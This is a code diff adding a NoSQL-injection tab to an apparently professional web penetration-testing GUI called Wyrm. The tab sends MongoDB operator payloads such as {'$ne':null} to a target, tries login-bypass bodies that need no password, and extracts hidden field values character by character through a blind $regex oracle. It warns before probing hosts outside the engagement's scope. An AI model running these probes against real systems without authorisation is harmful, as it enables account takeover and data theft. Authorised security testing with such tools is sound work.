@@ -20,7 +20,7 @@ from PySide6.QtWidgets import QButtonGroup, QCheckBox, QComboBox, QFileDialog, Q
 from .common import BodyHighlighter, RawRequestHighlighter, _format_response, _pane, compose_request, mono, split_request
 from ..security import apiauthz, graphql as gql, reqexport, tools
 from ..security import apispec, bola, cachedeception, cachepoison, cors, csrf, deser, desync, exploit, exploitmatch
-from ..security import filechain, hostheader, openredirect, secsearch, smuggle, spray, ssti, xxe
+from ..security import filechain, hostheader, nosql, openredirect, secsearch, smuggle, spray, ssti, xxe
 from ..widgets import SkeletonOverlay
 
 
@@ -58,7 +58,7 @@ class ToolsTab(QWidget):
                               ("Cache Deception", self._cachedeception), ("Host Header", self._hostheader),
                               ("CORS", self._cors),
                               ("Deserialize", self._deser), ("File → RCE", self._filechain),
-                              ("SSTI", self._ssti), ("XXE", self._xxe),
+                              ("SSTI", self._ssti), ("XXE", self._xxe), ("NoSQL", self._nosql),
                               ("Open Redirect", self._openredir),
                               ("CSRF", self._csrf),
                               ("CVE Exploits", self._cveexp), ("Password Spray", self._spray),
@@ -2822,6 +2822,348 @@ class ToolsTab(QWidget):
             f"<pre style='white-space:pre-wrap'>{escape(svg)}</pre>",
         ]
         self.xx_out.setHtml("".join(parts))
+
+    # ---------------------------------------------------------------- NoSQL injection
+    def _nosql(self):
+        w = QWidget()
+        v = QVBoxLayout(w)
+        info = QLabel(
+            "<b>NoSQL-injection proof.</b> Turn a <i>suspected</i> MongoDB-style injection into a confirmed one — "
+            "<b>non-destructively</b>. Paste the captured JSON body; Wyrm swaps a string field for a query "
+            "<b>operator object</b> (<code>{\"$ne\":null}</code>, <code>{\"$gt\":\"\"}</code>, "
+            "<code>{\"$regex\":\".*\"}</code>) and compares the result. <b>Test operators</b> proves the value "
+            "reaches the query as structure; <b>Auth bypass</b> builds the no-password login bodies; "
+            "<b>Extract field</b> recovers a hidden value character by character with <code>$regex</code> anchors. "
+            "In-scope targets only.")
+        info.setWordWrap(True)
+        info.setObjectName("Muted")
+        v.addWidget(info)
+
+        trow = QHBoxLayout()
+        trow.addWidget(QLabel("Target"))
+        self.nq_url = mono(QLineEdit())
+        self.nq_url.setPlaceholderText("https://app.target/api/login")
+        trow.addWidget(self.nq_url, 1)
+        trow.addWidget(QLabel("Method"))
+        self.nq_method = QComboBox()
+        self.nq_method.addItems(["POST", "PUT", "PATCH", "GET"])
+        trow.addWidget(self.nq_method)
+        v.addLayout(trow)
+
+        v.addWidget(QLabel("JSON request body (the captured request — edited copy is sent)"))
+        self.nq_body = mono(QPlainTextEdit())
+        self.nq_body.setPlaceholderText('{"username": "admin", "password": "guess"}')
+        self.nq_body.setPlainText('{"username": "admin", "password": "guess"}')
+        self.nq_body.setFixedHeight(72)
+        self.nq_body.textChanged.connect(self._nosql_refresh_fields)
+        v.addWidget(self.nq_body)
+
+        frow = QHBoxLayout()
+        frow.addWidget(QLabel("Field"))
+        self.nq_field = QComboBox()
+        self.nq_field.setToolTip("Which JSON field to inject the operator into")
+        frow.addWidget(self.nq_field)
+        frow.addWidget(QLabel("User field"))
+        self.nq_user = mono(QLineEdit())
+        self.nq_user.setText("username")
+        self.nq_user.setFixedWidth(110)
+        frow.addWidget(self.nq_user)
+        frow.addWidget(QLabel("Pass field"))
+        self.nq_pass = mono(QLineEdit())
+        self.nq_pass.setText("password")
+        self.nq_pass.setFixedWidth(110)
+        frow.addWidget(self.nq_pass)
+        frow.addStretch(1)
+        v.addLayout(frow)
+
+        mrow = QHBoxLayout()
+        mrow.addWidget(QLabel("Success marker (optional)"))
+        self.nq_marker = mono(QLineEdit())
+        self.nq_marker.setPlaceholderText("a string shown only on success, e.g. Welcome or a token")
+        mrow.addWidget(self.nq_marker, 1)
+        v.addLayout(mrow)
+
+        brow = QHBoxLayout()
+        ob = QPushButton("Test operators")
+        ob.setObjectName("Primary")
+        ob.setToolTip("Swap the chosen field for each operator object and compare to the original response")
+        ob.clicked.connect(self._nosql_operators)
+        brow.addWidget(ob)
+        ab = QPushButton("Auth bypass")
+        ab.setToolTip("Send the no-password login-bypass bodies and detect a successful login")
+        ab.clicked.connect(self._nosql_bypass)
+        brow.addWidget(ab)
+        eb = QPushButton("Extract field (blind)")
+        eb.setToolTip("Recover a hidden field value character by character via $regex anchors")
+        eb.clicked.connect(self._nosql_extract)
+        brow.addWidget(eb)
+        brow.addWidget(QLabel("Charset"))
+        self.nq_charset = QComboBox()
+        self.nq_charset.addItems(["printable", "alnum", "lower", "hex"])
+        brow.addWidget(self.nq_charset)
+        brow.addStretch(1)
+        v.addLayout(brow)
+
+        self.nq_out = QTextBrowser()
+        self.nq_out.setOpenLinks(False)
+        v.addWidget(self.nq_out, 1)
+        self._nosql_refresh_fields()
+        return w
+
+    def _nosql_refresh_fields(self):
+        cur = self.nq_field.currentText() if hasattr(self, "nq_field") else ""
+        fields = nosql.parse_fields(self.nq_body.toPlainText().strip())
+        self.nq_field.blockSignals(True)
+        self.nq_field.clear()
+        self.nq_field.addItems(fields)
+        if cur in fields:
+            self.nq_field.setCurrentText(cur)
+        elif "password" in fields:
+            self.nq_field.setCurrentText("password")
+        self.nq_field.blockSignals(False)
+
+    def _nosql_guard(self, host: str) -> bool:
+        eng = self.win.engagement
+        if eng and eng.scope and not eng.in_scope(host) and host not in self._confirmed_hosts:
+            ok = QMessageBox.question(
+                self, "Send a NoSQL-injection probe to an out-of-scope host?",
+                f"<b>{host}</b> is not in the scope of engagement '{eng.name}'.\n\n"
+                "Only test systems you are authorized to test. Proceed?",
+                QMessageBox.StandardButton.Yes | QMessageBox.StandardButton.No, QMessageBox.StandardButton.No)
+            if ok != QMessageBox.StandardButton.Yes:
+                return False
+            self._confirmed_hosts.add(host)
+        return True
+
+    def _nosql_target(self):
+        raw = self.nq_url.text().strip()
+        if not raw:
+            self.win.toast("Enter a target URL first.", 3000)
+            return None, None
+        base = raw if "://" in raw else "https://" + raw
+        host = urlparse(base).hostname
+        if not host:
+            self.win.toast("Enter a valid URL.", 3000)
+            return None, None
+        return base, host
+
+    def _nosql_body(self):
+        body = self.nq_body.toPlainText().strip()
+        if not body:
+            self.win.toast("Paste the JSON request body first.", 3000)
+            return None
+        if not nosql.is_json({"Content-Type": "application/json"}, body):
+            self.win.toast("That body isn't valid JSON.", 3000)
+            return None
+        return body
+
+    def _nosql_send(self, base, body):
+        """Send `body` as JSON with the chosen method. Returns a dict {status, text} or raises."""
+        import requests
+        px = self.win.proxies() if hasattr(self.win, "proxies") else None
+        vf = self.win.verify_tls() if hasattr(self.win, "verify_tls") else True
+        method = self.nq_method.currentText()
+        kw = {"headers": {"Content-Type": "application/json"}, "timeout": 15, "proxies": px,
+              "verify": vf, "allow_redirects": False}
+        if method == "GET":
+            kw["params"] = {"q": body}
+        else:
+            kw["data"] = body.encode("utf-8", "ignore")
+        r = requests.request(method, base, **kw)
+        return {"status": r.status_code, "text": r.text or ""}
+
+    def _nosql_operators(self):
+        base, host = self._nosql_target()
+        if not base:
+            return
+        body = self._nosql_body()
+        if body is None:
+            return
+        field = self.nq_field.currentText().strip()
+        if not field:
+            self.win.toast("Pick a field to inject.", 3000)
+            return
+        if not self._nosql_guard(host):
+            return
+        marker = self.nq_marker.text().strip() or None
+        self.nq_out.setHtml(f"<p style='color:#8d8d8d'>Testing operators on <code>{escape(field)}</code>…</p>")
+
+        def work():
+            baseline = self._nosql_send(base, body)
+            rows = []
+            changed_any = False
+            for p in nosql.operator_payloads():
+                nb = nosql.set_field(body, field, p["op"])
+                if nb is None:
+                    continue
+                try:
+                    resp = self._nosql_send(base, nb)
+                except Exception as e:  # noqa: BLE001
+                    rows.append({"label": p["label"], "err": str(e)})
+                    continue
+                changed = nosql.is_true(baseline, resp, marker)
+                changed_any = changed_any or changed
+                rows.append({"label": p["label"], "note": p["note"], "changed": changed,
+                             "status": resp["status"], "body": nb})
+            return {"baseline": baseline.get("status"), "rows": rows, "changed": changed_any}
+
+        self.win.runner.run(work, self._nosql_operators_show)
+
+    def _nosql_operators_show(self, ok, result):
+        if not ok:
+            self.nq_out.setHtml(f"<pre style='color:#da1e28;white-space:pre-wrap'>Probe failed: "
+                                f"{escape(str(result))}</pre>")
+            return
+        v = nosql.verdict_operator(result["changed"])
+        colour = "#da1e28" if result["changed"] else "#8d8d8d"
+        head = "⚠ NoSQL injection confirmed" if result["changed"] else "No operator took effect"
+        rows = ["<table cellpadding=4 style='border-collapse:collapse'>",
+                "<tr style='color:#8d8d8d'><th align=left>Operator</th><th align=left>Status</th>"
+                "<th align=left>Result</th></tr>"]
+        for r in result["rows"]:
+            if r.get("err"):
+                cell = f"<span style='color:#ff832b'>error: {escape(r['err'][:50])}</span>"
+                st = ""
+            else:
+                st = escape(str(r["status"]))
+                cell = ("<span style='color:#da1e28'><b>changed → injectable</b></span>" if r["changed"]
+                        else "<span style='color:#8d8d8d'>no change</span>")
+            rows.append(f"<tr><td><code>{escape(r['label'])}</code></td><td>{st}</td><td>{cell}</td></tr>")
+        rows.append("</table>")
+        parts = [f"<p style='color:{colour}'><b>{escape(head)}</b></p>",
+                 f"<p style='color:#8d8d8d'>{escape(v['detail'])}</p>",
+                 f"<p style='color:#8d8d8d'>Baseline status (original value): "
+                 f"{escape(str(result['baseline']))}</p>", "".join(rows)]
+        self.nq_out.setHtml("".join(parts))
+
+    def _nosql_bypass(self):
+        base, host = self._nosql_target()
+        if not base:
+            return
+        body = self._nosql_body()
+        if body is None:
+            return
+        if not self._nosql_guard(host):
+            return
+        user_field = self.nq_user.text().strip() or "username"
+        pass_field = self.nq_pass.text().strip() or "password"
+        username = json.loads(body).get(user_field) if user_field in nosql.parse_fields(body) else None
+        username = username if isinstance(username, str) else None
+        marker = self.nq_marker.text().strip() or None
+        self.nq_out.setHtml("<p style='color:#8d8d8d'>Sending the authentication-bypass bodies…</p>")
+
+        def work():
+            baseline = self._nosql_send(base, body)   # the real (wrong) password = failing baseline
+            rows, bypassed = [], False
+            for b in nosql.authbypass_bodies(body, user_field, pass_field, username):
+                try:
+                    resp = self._nosql_send(base, b["body"])
+                except Exception as e:  # noqa: BLE001
+                    rows.append({"label": b["label"], "err": str(e)})
+                    continue
+                ok_in = nosql.is_true(baseline, resp, marker)
+                bypassed = bypassed or ok_in
+                rows.append({"label": b["label"], "note": b["note"], "ok": ok_in,
+                             "status": resp["status"], "body": b["body"]})
+            return {"rows": rows, "bypassed": bypassed, "baseline": baseline.get("status")}
+
+        self.win.runner.run(work, self._nosql_bypass_show)
+
+    def _nosql_bypass_show(self, ok, result):
+        if not ok:
+            self.nq_out.setHtml(f"<pre style='color:#da1e28;white-space:pre-wrap'>Bypass probe failed: "
+                                f"{escape(str(result))}</pre>")
+            return
+        v = nosql.verdict_bypass(result["bypassed"])
+        colour = "#da1e28" if result["bypassed"] else "#8d8d8d"
+        head = "⚠ Authentication bypass confirmed" if result["bypassed"] else "No authentication bypass"
+        parts = [f"<p style='color:{colour}'><b>{escape(head)}</b></p>",
+                 f"<p style='color:#8d8d8d'>{escape(v['detail'])}</p>",
+                 f"<p style='color:#8d8d8d'>Failing baseline status (real wrong password): "
+                 f"{escape(str(result['baseline']))}</p>"]
+        for r in result["rows"]:
+            if r.get("err"):
+                parts.append(f"<p style='color:#ff832b'><code>{escape(r['label'])}</code>: "
+                             f"{escape(r['err'][:60])}</p>")
+                continue
+            tag = ("<span style='color:#da1e28'><b>logged in</b></span>" if r["ok"]
+                   else "<span style='color:#8d8d8d'>rejected</span>")
+            parts.append(f"<p><code>{escape(r['label'])}</code> → status {escape(str(r['status']))} {tag}<br>"
+                         f"<span style='color:#8d8d8d'>{escape(r['note'])}</span></p>")
+            if r["ok"]:
+                parts.append(f"<pre style='white-space:pre-wrap'>{escape(r['body'])}</pre>")
+        self.nq_out.setHtml("".join(parts))
+
+    def _nosql_extract(self):
+        base, host = self._nosql_target()
+        if not base:
+            return
+        body = self._nosql_body()
+        if body is None:
+            return
+        field = self.nq_field.currentText().strip()
+        if not field:
+            self.win.toast("Pick the field to extract.", 3000)
+            return
+        if not self._nosql_guard(host):
+            return
+        marker = self.nq_marker.text().strip() or None
+        user_field = self.nq_user.text().strip() or "username"
+        cs = nosql.charset(self.nq_charset.currentText())
+        self.nq_out.setHtml(f"<p style='color:#8d8d8d'>Extracting <code>{escape(field)}</code> via $regex "
+                            "(this sends many requests)…</p>")
+
+        def work():
+            # Pin the username to the captured account so the oracle is about this record's field.
+            pinned = body
+            uname = json.loads(body).get(user_field)
+            if isinstance(uname, str):
+                pinned = nosql.set_field(body, user_field, uname) or body
+            baseline = self._nosql_send(base, pinned)   # original (field doesn't match) = failing baseline
+            recovered, steps = "", 0
+            max_len = 64
+            while len(recovered) < max_len:
+                found = None
+                for s in nosql.extraction_step(pinned, field, recovered, cs):
+                    steps += 1
+                    try:
+                        resp = self._nosql_send(base, s["body"])
+                    except Exception as e:  # noqa: BLE001
+                        return {"err": str(e), "recovered": recovered, "steps": steps}
+                    if nosql.is_true(baseline, resp, marker):
+                        found = s["char"]
+                        break
+                if found is None:
+                    break   # no char matched -> end of string (or not extractable further)
+                recovered += found
+            return {"recovered": recovered, "steps": steps, "charset": self.nq_charset.currentText()}
+
+        self.win.runner.run(work, self._nosql_extract_show)
+
+    def _nosql_extract_show(self, ok, result):
+        if not ok:
+            self.nq_out.setHtml(f"<pre style='color:#da1e28;white-space:pre-wrap'>Extraction failed: "
+                                f"{escape(str(result))}</pre>")
+            return
+        if result.get("err"):
+            self.nq_out.setHtml(f"<p style='color:#ff832b'>Stopped after {escape(str(result['steps']))} "
+                                f"requests: {escape(result['err'][:80])}</p>"
+                                f"<p>Recovered so far: <code>{escape(result.get('recovered',''))}</code></p>")
+            return
+        rec = result["recovered"]
+        if rec:
+            parts = [f"<p style='color:#da1e28'><b>⚠ Extracted value</b></p>",
+                     f"<pre style='white-space:pre-wrap'>{escape(rec)}</pre>",
+                     f"<p style='color:#8d8d8d'>{escape(str(len(rec)))} characters in "
+                     f"{escape(str(result['steps']))} requests over the <b>{escape(result['charset'])}</b> "
+                     "charset. The field's contents leaked through a $regex oracle — NoSQL injection with data "
+                     "extraction.</p>"]
+        else:
+            parts = ["<p style='color:#8d8d8d'>Nothing extracted — no character matched the first position. "
+                     "The $regex operator may be rejected (the field is cast to a string), the oracle (success "
+                     "marker / status differential) may not fire, or the charset is too narrow. Confirm with "
+                     "<b>Test operators</b> first.</p>"]
+        self.nq_out.setHtml("".join(parts))
 
     # ---------------------------------------------------------------- Open redirect proof
     def _openredir(self):
